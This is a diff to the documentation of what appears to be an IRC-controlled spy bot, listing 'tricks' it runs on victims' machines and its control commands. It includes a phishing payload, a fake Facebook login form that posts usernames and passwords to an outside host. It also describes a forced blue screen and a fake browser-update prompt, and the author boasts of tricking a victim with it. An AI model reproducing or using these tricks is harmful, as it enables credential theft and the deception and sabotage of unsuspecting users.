@@ -24,3 +24,11 @@ This command comes with `home made tricks`. And they're as follows:
 - BlueScreenOfDeath: This one needs no explanation but one thing to markdown, it needs **ADMIN**!  
 - FakeWebsitePage: This trick is a great one. Opens a web page in the default browser containing the parameter `content` in the format: TITLE|BODY. [Ex: sev 5 `You need to login first - Facebook|<form action="http://somewebsite/facebook-login.php" method="post"><input type="Text" name="user" placeholder="Username"><BR><input type="password" name="pass" placeholder="Password"><BR><input type="submit" value="Click here to login" name="submit"></form>`]. Not short yeah? :|  
 - FakeBrowserUpdate: This one is my favorite (AlMA PRO LEADER is speaking). This one checks for any running browser and shows a message to the user that the browser needs updating `Please allow any further operations.`. I've seen someone falling for it :') And by the way it doesn't close the browser :| (How the hell did it trick him? :|)  
+# Non-Common Commands
+Now those are very few, three to be specific:
+1. gs: Get Setting: This one tells the bot to fetch the setting name sent as the only parameter and send it to you. [Ex: gs server ==> response: Setting (server) is set to http(s)://host]  
+2. rjc: ReJoin Channel: If the bot is kicked or some error happened and the bot never came back to the channel automatically, this command tells it to come back.  
+3. help: This is easy to guess.  
+# Master Nick Commands
+This nickname has more commands than the [IRC bot](https://github.com/almapro/AlMA.PRO.SPY/wiki/IRC-Bot) does.  
+At the moment, none are present.
